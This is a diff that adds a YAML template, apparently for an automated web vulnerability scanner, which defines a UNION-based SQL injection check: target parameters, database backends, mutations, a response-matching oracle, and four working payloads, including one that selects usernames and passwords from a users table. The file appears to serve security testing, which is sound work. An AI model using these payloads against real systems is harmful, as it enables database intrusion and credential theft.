@@ -1,0 +1,52 @@
+id: sqli-union-column-exfil
+vuln_class: sqli
+title: UNION-based SQLi data exfiltration via a result-returning parameter
+tech_signature:
+  surface:
+  - id
+  - search
+  - q
+  - category
+  - product
+  - sort
+  - order
+  - filter
+  - query
+  backend:
+  - sql
+  - mysql
+  - mariadb
+  - postgres
+  - mssql
+  - oracle
+  - sqlite
+injection_points:
+- in: query-param
+  field: id|cat|category|product|sort|order
+- in: json-body
+  field: id|search|filter|query
+payloads:
+- ''' UNION SELECT NULL,NULL,NULL-- -'
+- ''' UNION SELECT 1,concat(0x4d41524b4552,version()),3-- -'
+- -1 UNION SELECT NULL,table_name,NULL FROM information_schema.tables-- -
+- ''' UNION SELECT username,password,NULL FROM users-- -'
+mutations:
+- url-encode
+- comment-variant
+- case-toggle
+oracle:
+  type: data-exfil-match
+  signal: attacker-chosen data (a MARKER token, version string, or rows from a named
+    table/column) appears verbatim in the response body where application data is
+    normally rendered
+  detect:
+    injected_value_in_body: true
+    status_in:
+    - 200
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: SQL Injection/README.md
